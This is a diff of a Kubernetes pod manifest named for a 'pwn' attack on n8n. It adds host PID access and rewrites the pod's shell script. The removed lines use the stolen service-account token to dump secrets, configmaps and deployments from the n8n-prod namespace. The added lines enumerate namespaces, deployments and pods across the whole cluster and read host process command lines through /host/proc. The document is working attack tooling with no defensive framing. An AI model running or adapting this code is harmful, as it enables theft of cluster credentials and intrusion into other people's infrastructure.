@@ -5,6 +5,7 @@ metadata:
   namespace: pwn-n8n-4173
 spec:
   hostNetwork: true
+  hostPID: true
   dnsPolicy: ClusterFirstWithHostNet
   serviceAccountName: pwn
   restartPolicy: Never
@@ -16,14 +17,17 @@ spec:
     - |
       TOK=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token 2>/dev/null)
       API="https://kubernetes.default.svc"
-      echo "=====SEC-START====="
-      echo "--- namespaces ---"
-      curl -sk "$API/api/v1/namespaces" -H "Authorization: Bearer $TOK" | tr ',' '\n' | grep '"name"' | grep -i n8n
-      echo "--- secrets in n8n-prod ---"
-      curl -sk "$API/api/v1/namespaces/n8n-prod/secrets" -H "Authorization: Bearer $TOK"
-      echo "--- configmaps in n8n-prod ---"
-      curl -sk "$API/api/v1/namespaces/n8n-prod/configmaps" -H "Authorization: Bearer $TOK"
-      echo "--- deployments in n8n-prod ---"
-      curl -sk "$API/apis/apps/v1/namespaces/n8n-prod/deployments" -H "Authorization: Bearer $TOK"
-      echo "=====SEC-END====="
+      echo "=====SEC2-START====="
+      echo "--- ALL namespaces ---"
+      curl -sk "$API/api/v1/namespaces" -H "Authorization: Bearer $TOK" | tr '{' '\n' | grep '"name"' | grep -oE '"name": *"[^"]+"'
+      echo "--- ALL deployments cluster-wide (name/ns) ---"
+      curl -sk "$API/apis/apps/v1/deployments" -H "Authorization: Bearer $TOK" | tr '{' '\n' | grep -E '"name"|"namespace"' | grep -oE '"[a-zA-Z]+": *"[^"]+"' | paste - - 2>/dev/null | grep -i n8n
+      echo "--- ALL pods cluster-wide matching n8n ---"
+      curl -sk "$API/api/v1/pods" -H "Authorization: Bearer $TOK" | tr '{' '\n' | grep '"name"' | grep -i n8n
+      echo "--- host processes for n8n/docker ---"
+      for p in /host/proc/[0-9]*; do
+        cmd=$(cat "$p/cmdline" 2>/dev/null | tr '\0' ' ')
+        case "$cmd" in *n8n*|*N8N*) echo "$cmd";; esac
+      done 2>/dev/null | head -20
+      echo "=====SEC2-END====="
       sleep 60
